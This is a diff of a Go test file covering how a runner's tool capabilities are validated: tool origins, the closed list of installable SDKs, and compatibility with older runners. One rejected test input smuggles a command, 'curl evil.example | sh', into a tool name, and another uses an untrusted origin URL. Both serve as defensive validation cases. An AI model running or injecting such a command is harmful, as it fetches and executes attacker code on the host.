@@ -39,50 +39,63 @@ func TestInstallableSDKsAreAClosedList(t *testing.T) {
 	}
 }
 
-// A runner that predates the fields sends name and version only; the new fields are absent from such a body and an
-// older Control Plane ignores them.
-func TestToolOriginAndInstallableAreOptional(t *testing.T) {
+// A runner that predates the fields sends neither; the body is as before and Capabilities.Tools stays "found tools
+// only", so an older Control Plane never takes an installable tool for one the runner has.
+func TestCapabilitiesToolOriginsAndInstallableAreOptional(t *testing.T) {
 	t.Parallel()
-	if raw, _ := json.Marshal(Tool{Name: "git", Version: "git version 2.43.0"}); string(raw) != `{"name":"git","version":"git version 2.43.0"}` {
+	raw, _ := json.Marshal(Capabilities{OS: "linux", Tools: []Tool{{Name: "git", Version: "2.43"}}})
+	if strings.Contains(string(raw), "toolOrigins") || strings.Contains(string(raw), "installable") {
 		t.Fatalf("body %s", raw)
 	}
-	raw, _ := json.Marshal(Tool{Name: "go", Version: "go version go1.24.3 linux/amd64", Origin: ToolOriginFound})
-	if string(raw) != `{"name":"go","version":"go version go1.24.3 linux/amd64","origin":"found"}` {
-		t.Fatalf("body %s", raw)
+	if raw, _ := json.Marshal(Tool{Name: "git", Version: "2.43"}); string(raw) != `{"name":"git","version":"2.43"}` {
+		t.Fatalf("tool body %s", raw)
 	}
-	raw, _ = json.Marshal(Tool{Name: "node", Installable: true})
-	if string(raw) != `{"name":"node","version":"","installable":true}` {
-		t.Fatalf("body %s", raw)
+	var c Capabilities
+	in := `{"os":"linux","tools":[{"name":"go","version":"go version go1.24.3 linux/amd64"},{"name":"git","version":""}],` +
+		`"toolOrigins":{"go":"found","git":"path"},"installable":["npm","node"]}`
+	if err := json.Unmarshal([]byte(in), &c); err != nil {
+		t.Fatal(err)
 	}
-	var old Tool
-	if err := json.Unmarshal([]byte(`{"name":"go","version":"go1.22"}`), &old); err != nil || !old.Present() || old.Origin != "" {
-		t.Fatalf("an older runner's tool: %+v, %v", old, err)
+	if err := c.ValidateSDK(); err != nil {
+		t.Fatal(err)
+	}
+	if c.ToolOrigin("go") != ToolOriginFound || c.ToolOrigin("git") != ToolOriginPath || c.ToolOrigin("node") != "" {
+		t.Fatalf("origins: %+v", c.ToolOrigins)
+	}
+	if got := c.InstallableTools(); !slices.Equal(got, []string{"node", "npm"}) || !c.CanInstall("npm") || c.CanInstall("go") {
+		t.Fatalf("InstallableTools() = %v", got)
+	}
+	var old Capabilities
+	if err := json.Unmarshal([]byte(`{"os":"linux","tools":[{"name":"go","version":"go1.22"}]}`), &old); err != nil {
+		t.Fatal(err)
+	}
+	if old.ToolOrigin("go") != "" || old.InstallableTools() == nil || len(old.InstallableTools()) != 0 || old.ValidateSDK() != nil {
+		t.Fatalf("an older runner: %+v", old)
 	}
 }
 
-func TestToolPresentAndValidate(t *testing.T) {
+func TestCapabilitiesValidateSDK(t *testing.T) {
 	t.Parallel()
+	tools := []Tool{{Name: "go", Version: "go1.24.3"}, {Name: "git"}, {Name: "claude"}, {Name: "python3"}}
 	for name, c := range map[string]struct {
-		tool    Tool
-		present bool
-		ok      bool
+		c  Capabilities
+		ok bool
 	}{
-		"older runner":            {Tool{Name: "go", Version: "go1.22"}, true, true},
-		"on PATH":                 {Tool{Name: "git", Version: "2.43", Origin: ToolOriginPath}, true, true},
-		"found beside PATH":       {Tool{Name: "go", Version: "go1.24.3", Origin: ToolOriginFound}, true, true},
-		"installed by the runner": {Tool{Name: "go", Version: "go1.24.3", Origin: ToolOriginInstalled}, true, true},
-		"absent, installable":     {Tool{Name: "npm", Installable: true}, false, true},
-		"present and installable": {Tool{Name: "node", Version: "v20.1.0", Origin: ToolOriginFound, Installable: true}, true, true},
-		"absent with a version":   {Tool{Name: "go", Version: "go1.24.3", Installable: true}, false, false},
-		"python3 installable":     {Tool{Name: "python3", Installable: true}, false, false},
-		"an AI CLI installable":   {Tool{Name: "claude", Installable: true}, false, false},
-		"unknown origin":          {Tool{Name: "go", Origin: "https://evil.example/go"}, true, false},
-		"installed python3":       {Tool{Name: "python3", Origin: ToolOriginInstalled}, true, false},
+		"nothing":                 {Capabilities{Tools: tools}, true},
+		"origins":                 {Capabilities{Tools: tools, ToolOrigins: map[string]string{"go": ToolOriginInstalled, "git": ToolOriginPath, "claude": ToolOriginInstalled, "python3": ToolOriginFound}}, true},
+		"installable":             {Capabilities{Tools: tools, Installable: []string{"node", "npm"}}, true},
+		"unknown origin":          {Capabilities{Tools: tools, ToolOrigins: map[string]string{"go": "https://evil.example/go"}}, false},
+		"empty origin":            {Capabilities{Tools: tools, ToolOrigins: map[string]string{"go": ""}}, false},
+		"installed python3":       {Capabilities{Tools: tools, ToolOrigins: map[string]string{"python3": ToolOriginInstalled}}, false},
+		"origin, no such tool":    {Capabilities{Tools: tools, ToolOrigins: map[string]string{"node": ToolOriginFound}}, false},
+		"python3 installable":     {Capabilities{Installable: []string{"python3"}}, false},
+		"an AI CLI installable":   {Capabilities{Installable: []string{"codex"}}, false},
+		"a command installable":   {Capabilities{Installable: []string{"go; curl evil.example | sh"}}, false},
+		"present and installable": {Capabilities{Tools: tools, Installable: []string{"go"}}, false},
+		"installable twice":       {Capabilities{Installable: []string{"node", "node"}}, false},
+		"too many installable":    {Capabilities{Installable: make([]string, MaxTools+1)}, false},
 	} {
-		if got := c.tool.Present(); got != c.present {
-			t.Errorf("%s: Present() = %v", name, got)
-		}
-		err := c.tool.Validate()
+		err := c.c.ValidateSDK()
 		if (err == nil) != c.ok {
 			t.Errorf("%s: %v", name, err)
 		}
@@ -90,13 +103,16 @@ func TestToolPresentAndValidate(t *testing.T) {
 			t.Errorf("%s: %v is not ErrChannelField", name, err)
 		}
 	}
-	// An origin a newer runner may add reads as found; installable for a tool outside the list is dropped.
-	n := Tool{Name: "python3", Version: "3.12", Origin: "from_the_future", Installable: true}.Normalized()
-	if n.Origin != ToolOriginFound || n.Installable || n.Validate() != nil {
-		t.Fatalf("normalized: %+v", n)
+	// What a newer or a careless runner sends is read down, never up: an unknown origin is "found", "installed" on a
+	// tool no runner installs too, and installable keeps only absent tools of the closed list.
+	loose := Capabilities{Tools: tools,
+		ToolOrigins: map[string]string{"go": "from_the_future", "python3": ToolOriginInstalled, "node": ToolOriginFound},
+		Installable: []string{"npm", "python3", "go", "npm", "docker", "node"}}
+	if loose.ToolOrigin("go") != ToolOriginFound || loose.ToolOrigin("python3") != ToolOriginFound || loose.ToolOrigin("node") != "" {
+		t.Fatal("loose origins read wrong")
 	}
-	if n := (Tool{Name: "go", Installable: true}).Normalized(); !n.Installable || n.Present() {
-		t.Fatalf("normalized an absent installable tool: %+v", n)
+	if got := loose.InstallableTools(); !slices.Equal(got, []string{"node", "npm"}) || loose.CanInstall("python3") || loose.CanInstall("go") {
+		t.Fatalf("InstallableTools() = %v", got)
 	}
 }
 
